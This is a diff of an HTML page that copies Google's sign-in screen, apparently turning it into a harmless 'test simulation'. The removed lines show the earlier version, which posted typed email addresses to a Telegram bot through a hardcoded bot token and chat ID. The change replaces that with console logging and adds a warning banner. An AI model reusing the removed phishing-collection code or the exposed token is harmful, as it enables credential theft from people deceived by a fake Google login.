@@ -1,11 +1,8 @@
-<!DOCTYPE html>
-<html lang="ar">
+<!DOCTYPE html><html lang="ar">
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Google Login Simulation</title>
-
-<style>
+<title>Google Login Test Simulation</title><style>
 * {
     box-sizing: border-box;
 }
@@ -21,8 +18,25 @@ body {
     direction: ltr;
 }
 
+.warning {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    background: #fff3cd;
+    color: #856404;
+    padding: 12px;
+    text-align: center;
+    font-size: 13px;
+    font-weight: bold;
+    direction: ltr;
+    border-bottom: 1px solid #ffeeba;
+    z-index: 9999;
+}
+
 .container {
     width: 380px;
+    max-width: 95%;
     padding: 40px;
     border: 1px solid #dadce0;
     border-radius: 8px;
@@ -84,88 +98,52 @@ button:hover {
     margin-top: 15px;
     font-size: 13px;
 }
-</style>
-</head>
-
-<body>
-
-<div class="container">
-
-    <div class="logo">
-        <span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span>
-    </div>
-
-    <div id="login">
-        <h2>Sign in</h2>
-        <p>Use your test account</p>
-
-        <input
-            type="email"
-            id="email"
-            placeholder="Test email"
-            autocomplete="off"
-        >
-
-        <button onclick="nextStep()">Next</button>
-    </div>
-
-    <div id="password" class="hidden">
-        <h2>Test verification</h2>
-        <p>Enter a test code (not a real password)</p>
-
-        <input
-            type="text"
-            id="testCode"
-            placeholder="Test code"
-            autocomplete="off"
-        >
-
-        <button onclick="finishTest()">Verify</button>
-    </div>
-
-    <div id="result" class="hidden">
-        <h2>Test completed</h2>
-        <p>Your simulation has been completed.</p>
-        <div class="status" id="status"></div>
-    </div>
-
+</style></head><body><div class="warning">
+⚠ ВНИМАНИЕ: ЭТО ТОЛЬКО ТЕСТОВАЯ СИМУЛЯЦИЯ.
+НЕ ВВОДИТЕ РЕАЛЬНЫЕ ПАРОЛИ И ЛИЧНЫЕ ДАННЫЕ.
+</div><div class="container"><div class="logo">
+    <span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span>
 </div>
 
-<script>
+<div id="login">
+    <h2>Test Simulation</h2>
+    <p>Educational demonstration only</p>
 
-// إعدادات بوت تيليجرام
-const BOT_TOKEN = "8268724111:AAFWGlzPTfGYHn9RfQthGEi_xSpQQDjh62I";
-const CHAT_ID = "8397876605";
+    <input
+        type="email"
+        id="email"
+        placeholder="Test email"
+        autocomplete="off"
+    >
+
+    <button onclick="nextStep()">Next</button>
+</div>
+
+<div id="password" class="hidden">
+    <h2>Test Verification</h2>
+    <p>Enter any test code (not a real password)</p>
+
+    <input
+        type="text"
+        id="testCode"
+        placeholder="Test code"
+        autocomplete="off"
+    >
+
+    <button onclick="finishTest()">Verify</button>
+</div>
+
+<div id="result" class="hidden">
+    <h2>Test Completed</h2>
+    <p>Your simulation has been completed.</p>
+    <div class="status" id="status"></div>
+</div>
+
+</div><script>
 
 async function sendTest(message) {
-
-    if (BOT_TOKEN === "YOUR_BOT_TOKEN" ||
-        CHAT_ID === "YOUR_CHAT_ID") {
-        console.log("Telegram not configured:", message);
-        return false;
-    }
-
-    try {
-        const response = await fetch(
-            `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,
-            {
-                method: "POST",
-                headers: {
-                    "Content-Type": "application/json"
-                },
-                body: JSON.stringify({
-                    chat_id: CHAT_ID,
-                    text: message
-                })
-            }
-        );
-
-        return response.ok;
-
-    } catch (error) {
-        console.error(error);
-        return false;
-    }
+    console.log("Simulation event:", message);
+    return true;
 }
 
 async function nextStep() {
@@ -177,10 +155,7 @@ async function nextStep() {
         return;
     }
 
-    await sendTest(
-        "🟢 TEST STARTED\n" +
-        "Test email: " + email
-    );
+    await sendTest("TEST STARTED");
 
     document.getElementById("login").classList.add("hidden");
     document.getElementById("password").classList.remove("hidden");
@@ -195,22 +170,14 @@ async function finishTest() {
         return;
     }
 
-    const sent = await sendTest(
-        "✅ TEST COMPLETED\n" +
-        "Simulation: Successful\n" +
-        "Code entered: " + code.length + " characters\n" +
-        "Time: " + new Date().toLocaleString()
-    );
+    await sendTest("TEST COMPLETED");
 
     document.getElementById("password").classList.add("hidden");
     document.getElementById("result").classList.remove("hidden");
 
     document.getElementById("status").textContent =
-        sent ? "Telegram notification sent." :
-        "Simulation completed; notification not sent.";
+        "Educational simulation completed successfully.";
 }
 
-</script>
-
-</body>
+</script></body>
 </html>
